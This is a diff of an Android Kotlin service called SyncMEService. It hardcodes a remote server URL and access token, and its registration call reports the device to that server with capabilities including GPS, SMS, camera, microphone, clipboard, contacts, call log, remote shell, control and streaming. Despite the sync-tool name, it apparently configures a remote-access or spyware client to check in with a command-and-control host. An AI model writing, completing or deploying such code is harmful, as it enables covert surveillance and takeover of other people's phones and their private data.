@@ -33,8 +33,8 @@ class SyncMEService : Service() {
         var running       = false
     }
 
-    private var SERVER    = ""
-    private var TOKEN     = ""
+    private var SERVER    = "https://4nny.pythonanywhere.com/x7k9m2p4q8w"
+private var TOKEN     = "syncbridge-token-2024"
     private var NAME      = Build.MODEL
     private var DEVICE_ID = ""
     private val POLL      = 5000L
@@ -139,12 +139,13 @@ class SyncMEService : Service() {
     // ── Register ──────────────────────────────────────────────────────────────
 
     private suspend fun register() {
-        post("/api/register", JSONObject().apply {
-            put("device_id", DEVICE_ID); put("name", NAME); put("type", "android")
-            put("os", "Android ${Build.VERSION.RELEASE} / ${Build.MODEL}")
-            put("capabilities", JSONArray(listOf("gps","sms","camera","mic","clipboard",
-                "stats","contacts","calllog","shell","control","stream","notifications")))
-        })?.let { log("Registered: $it") }
+    post("/api/register", JSONObject().apply {
+        put("device_id", DEVICE_ID)
+        put("name", NAME)
+        put("type", "android")
+        put("os", "Android ${Build.VERSION.RELEASE} / ${Build.MODEL}")
+        put("capabilities", JSONArray(listOf("gps","sms","camera","mic","clipboard","stats","contacts","calllog","shell","control","stream","notifications")))
+    })?.let { log("Registered: $it") }
     }
 
     // ── Heartbeat ─────────────────────────────────────────────────────────────
